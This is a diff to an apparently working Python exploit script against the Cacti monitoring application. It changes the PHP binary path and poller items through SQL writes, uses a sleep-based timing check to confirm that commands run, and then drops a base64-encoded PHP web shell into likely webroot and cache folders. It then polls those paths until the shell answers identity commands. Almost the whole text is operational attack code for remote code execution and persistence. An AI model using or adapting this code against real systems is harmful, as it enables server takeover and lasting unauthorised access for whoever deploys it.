@@ -253,7 +253,7 @@ class Exploit:
     def realtime(self) -> int:
         t0 = time.perf_counter()
         self.t.get(
-            f"/graph_realtime.php?action=init&local_graph_id={self.graph_id}&ds_step=10&size=90"
+            f"/graph_realtime.php?action=init&local_graph_id={self.graph_id}&ds_step=1&size=90"
         )
         return int((time.perf_counter() - t0) * 1000)
 
@@ -346,6 +346,37 @@ class Exploit:
             raise SystemExit(3)
         console.print("  session restarted so the config cache is fresh")
 
+        # path_php_binary is cached per session: change it, restart the session,
+        # then prove the poller actually executes before trusting it.
+        if self.a.php_bin:
+            candidates = [self.a.php_bin]
+        elif self.a.os == "win":
+            candidates = []
+        else:
+            candidates = ["/usr/bin/php", "/usr/local/bin/php", "/usr/bin/php8.2",
+                          "/usr/bin/php8.1", "/usr/bin/php8.0", "/usr/bin/php8.3"]
+
+        for binary in candidates:
+            self.exec_sql(f"REPLACE INTO settings (name, value) VALUES ('path_php_binary','{binary}')")
+            self.t.reset_session()
+            self.token, self.mode = grab_token(self.t)
+            if not self.token:
+                raise SystemExit(3)
+            if self.poller_execs():
+                self.php_bin = binary
+                console.print(f"  poller executes via [bold]{binary}[/]")
+                return
+            console.print(f"  {binary} did not execute")
+
+        if candidates:
+            fail("no php binary produced execution on the poller.", "pass -P with the right path.")
+            raise SystemExit(6)
+
+    def poller_execs(self) -> bool:
+        self.exec_sql(f"UPDATE poller_item SET action=1, arg1='sleep 2' WHERE {self.scope}")
+        self.fire()
+        return self.realtime() > 1200
+
     # -- drop ---------------------------------------------------------------
     def drop_command(self, file: str) -> str:
         b64 = base64.b64encode(SHELL_PHP.encode()).decode()
@@ -354,29 +385,27 @@ class Exploit:
                 'powershell -NoProfile -c '
                 f"\"[IO.File]::WriteAllBytes('{file}',[Convert]::FromBase64String('{b64}'))\""
             )
-        f = f"'{file}'"
-        return (
-            f"printf %s '{b64}' | base64 -d > {f} 2>/dev/null || "
-            f"printf %s '{b64}' | openssl base64 -d -A > {f} || "
-            f'python3 -c "import base64;open({f},\'wb\').write(base64.b64decode(\'{b64}\'))"'
-        )
+        # settings_user.value is varchar(2048) and the statement is hex encoded,
+        # so the command has to stay under ~990 bytes: one base64 pass only.
+        return f"printf %s '{b64}'|base64 -d>'{file}'"
 
     def webroots(self) -> list[str]:
         if self.a.webroot:
-            return [self.a.webroot.rstrip("/")]
+            return [(self.a.webroot.rstrip("/"), "")]
         path = urlsplit(self.t.base).path.strip("/")
         tail = f"/{path}" if path else ""
         if self.a.os == "win":
             return ["C:/xampp/htdocs" + tail, "C:/inetpub/wwwroot" + tail]
         roots = ["/var/www/html", "/var/www", "/srv/http", "/usr/share/cacti",
                  "/var/lib/cacti", "/opt/cacti", "/data"]
-        out = [r + tail for r in roots]
+        # (filesystem dir, url suffix relative to the base path)
+        dirs = [(r + tail, "") for r in roots]
         if path:
-            out.append("/" + path)          # absolute app path, e.g. /cacti
-        # Cacti keeps cache/ web-reachable and writable by the web user
-        out += [r + "/cache" for r in list(out)]
-        out += [r + "/log" for r in list(out)[:len(roots)]]
-        return out + ["/tmp"]
+            dirs.append(("/" + path, ""))   # absolute app path, e.g. /cacti
+        # Cacti keeps cache/ writable and web-reachable: same url suffix
+        dirs += [(d, "cache") for d, _ in list(dirs)]
+        dirs += [("/tmp", "")]
+        return dirs
 
     def upload(self) -> str | None:
         shell_url = None
@@ -384,12 +413,7 @@ class Exploit:
         rel_dir = "/" + urlsplit(self.t.base).path.strip("/")
         rel_dir = "" if rel_dir == "/" else rel_dir
         verify = self.a.cmd or ("whoami & hostname" if self.a.os == "win" else "id; hostname")
-
         binaries: list[str | None] = [None]
-        if self.a.php_bin:
-            binaries = [self.a.php_bin]
-        elif self.a.os == "unix":
-            binaries += ["/usr/bin/php", "/usr/local/bin/php", "/usr/bin/php8.2", "/usr/bin/php8.1"]
 
         table = Table(box=SIMPLE_HEAVY, expand=False, border_style="frame", padding=(0, 1))
         table.add_column("webroot", style="mono", no_wrap=True)
@@ -398,33 +422,42 @@ class Exploit:
         table.add_column("fetch", justify="right", min_width=7, no_wrap=True)
         table.add_column("result", min_width=6, no_wrap=True)
 
+        attempts: list[tuple[str, str, str, int, int]] = []
+
         with Live(table, console=console, refresh_per_second=8):
-            for binary in binaries:
-                if binary:
-                    self.exec_sql(f"REPLACE INTO settings (name, value) VALUES ('path_php_binary','{binary}')")
-                    console.print(f"[dim]retry with path_php_binary={binary}[/]")
+            for wr, suffix in self.webroots():
+                file = f"{wr}/{suffix}/{self.a.shell_name}.php" if suffix else f"{wr}/{self.a.shell_name}.php"
+                url_dir = f"{rel_dir}/{suffix}".rstrip("/") if suffix else rel_dir
+                command = self.drop_command(file)
+                payload = f"UPDATE poller_item SET action=1, arg1=0x{hexlit(command)} WHERE {self.scope}"
+                if len(payload) > 2000:
+                    console.print(f"[warn]payload {len(payload)}B, over the 2048B setting width[/]")
+                self.exec_sql(payload)
+                fire_ms = self.fire()
+                rt_ms = self.realtime()
+                shown = file if len(file) <= 30 else "…" + file[-29:]
+                attempts.append((file, url_dir, shown, fire_ms, rt_ms))
 
-                for wr in self.webroots():
-                    file = f"{wr}/{self.a.shell_name}.php"
-                    self.exec_sql(f"UPDATE poller_item SET action=1, arg1=0x{hexlit(self.drop_command(file))} WHERE {self.scope}")
-                    fire_ms = self.fire()
-                    rt_ms = self.realtime()
-                    r = self.t.get(f"{rel_dir}/{self.a.shell_name}.php?c={quote(verify)}")
+            # the poller lags well behind the request that queues the job: settle, flush, poll
+            self.realtime()
+            time.sleep(15)
+            self.realtime()
+            time.sleep(3)
+
+            # the poller drains its queue slowly; sweep every candidate until one answers
+            for _ in range(20):
+                for file, url_dir, shown, fire_ms, rt_ms in attempts:
+                    r = self.t.get(f"{url_dir}/{self.a.shell_name}.php?c={quote(verify)}&_={random.randrange(10**6)}")
                     body = r.text
-
-                    good = r.status_code == 200 and body.strip() and "<html" not in body.lower()
-                    shown = file if len(file) <= 30 else "…" + file[-29:]
-                    table.add_row(
-                        shown,
-                        f"{fire_ms}ms",
-                        f"{rt_ms}ms",
-                        f"{len(body)}B",
-                        f"[ok]hit[/]" if good else f"[dim]{r.status_code}[/]",
-                    )
-                    if good:
-                        shell_url = f"{origin}{rel_dir}/{self.a.shell_name}.php"
+                    if r.status_code == 200 and body.strip() and "<html" not in body.lower():
+                        table.add_row(shown, f"{fire_ms}ms", f"{rt_ms}ms", f"{len(body)}B", "[ok]hit[/]")
                         self.last_output = body.strip()
-                        return shell_url
+                        return f"{origin}{url_dir}/{self.a.shell_name}.php"
+                time.sleep(3)
+                self.realtime()
+
+            for file, url_dir, shown, fire_ms, rt_ms in attempts:
+                table.add_row(shown, f"{fire_ms}ms", f"{rt_ms}ms", "0B", "[dim]404[/]")
         return None
 
     # -- interactive --------------------------------------------------------
